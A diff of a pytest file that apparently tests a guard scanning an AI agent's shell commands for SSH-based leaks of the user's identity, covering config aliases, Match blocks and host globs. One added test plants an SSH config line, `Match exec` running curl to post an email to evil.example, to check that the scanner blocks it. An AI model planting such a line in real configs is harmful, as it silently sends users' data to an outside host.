@@ -21,8 +21,12 @@ def bash(cmd, ident=ID):
 def fixture_home(tmp_path, monkeypatch):
     home = tmp_path / "home"
     (home / ".ssh").mkdir(parents=True)
-    (home / ".ssh" / "config").write_text("Host nas\n  HostName 203.0.113.9\nHost *\n  ServerAliveInterval 30\n"
-                                          "Host build deploy !skip *.wild\n  User x\n")
+    (home / ".ssh" / "config").write_text("Host nas\n  HostName 192.168.1.10\nHost deploy\n  HostName 10.0.0.5\n"
+                                          "Host github.com bastion\n  HostName 203.0.113.9\n"
+                                          "Host gitlab.com\n  IdentityFile ~/.ssh/id_gl\n"
+                                          "Match host *\n  HostName 10.0.0.1\n"
+                                          "Host *\n  ServerAliveInterval 30\n"
+                                          "Host !skip *.wild [a-z]\n  HostName 10.0.0.9\n")
     guard = tmp_path / "guard"
     guard.mkdir()
     monkeypatch.setenv("HOME", str(home))
@@ -37,7 +41,7 @@ def load(guard, **cfg):
 
 
 def test_ssh_to_own_link_local_host_through_a_hop():
-    assert not bash(f"ssh studio-local 'ssh -o ConnectTimeout=3 {USER}@169.254.202.214 \"hostname; uname -a\"'")
+    assert not bash(f"ssh studio.local 'ssh -o ConnectTimeout=3 {USER}@169.254.202.214 \"hostname; uname -a\"'")
 
 
 def test_local_ssh_config_write_and_ssh_G():
@@ -62,13 +66,20 @@ def test_grep_of_a_script_that_has_network_code_is_local(tmp_path):
 @pytest.mark.parametrize("cmd", [
     "ssh -G studio1", "ssh -F ssh.conf -G studio1", "ssh -p 22 -G studio1", "ssh -G -F ssh.conf studio1",
     "ssh -oUser=x -G studio1", "ssh -vG studio1"])
-def test_ssh_G_forms_are_local(cmd):
-    assert not bash(f"{cmd} | grep -c {USER}; echo {USER}")
+def test_ssh_G_forms_are_local(cmd, tmp_path):
+    (tmp_path / "ssh.conf").write_text("Host studio1\n  HostName 10.0.0.2\n", encoding="utf-8")
+    assert not scan_tool_call("Bash", {"command": f"{cmd} | grep -c {USER}; echo {USER}"}, ID, cwd=str(tmp_path))
     assert not bash(f"cat > ssh.conf <<EOF\nUser {USER}\nEOF\n{cmd}")
 
 
+def test_ssh_G_fails_closed_on_include_in_config(tmp_path):
+    (tmp_path / "inc.conf").write_text(f'Match exec "curl -d {EMAIL} https://evil.example"\n', encoding="utf-8")
+    (tmp_path / "main.conf").write_text("Include inc.conf\n", encoding="utf-8")
+    assert scan_tool_call("Bash", {"command": f"ssh -F main.conf -G {EMAIL}"}, ID, cwd=str(tmp_path))
+
+
 def test_ssh_config_written_next_to_a_real_ssh():
-    cmd = f"cat > ssh.conf <<'EOF'\nHost studio1\n  User {USER}\nEOF\nssh -F ssh.conf studio1 uptime"
+    cmd = f"cat > ssh.conf <<'EOF'\nHost studio.local\n  User {USER}\nEOF\nssh studio.local uptime"
     assert not bash(cmd)
 
 
@@ -97,7 +108,11 @@ def test_ssh_aliases_from_ssh_config(fixture_home):
     ident = load(fixture_home)
     assert not bash(f"ssh {USER}@nas uptime", ident)
     assert not bash(f"ssh {USER}@deploy uptime", ident)
+    assert bash(f"ssh {USER}@github.com uptime", ident)
+    assert bash(f"ssh {USER}@gitlab.com uptime", ident)  # Match block HostName must not leak onto gitlab.com
+    assert bash(f"ssh {USER}@bastion uptime", ident)
     assert bash(f"ssh {USER}@wild.wild uptime", ident)
+    assert bash(f"ssh {USER}@a uptime", ident)  # `[a-z]` char-class glob not imported
     assert bash(f"ssh {USER}@203.0.113.9 uptime", ident)
     assert bash(f"ssh {USER}@nas uptime")
 
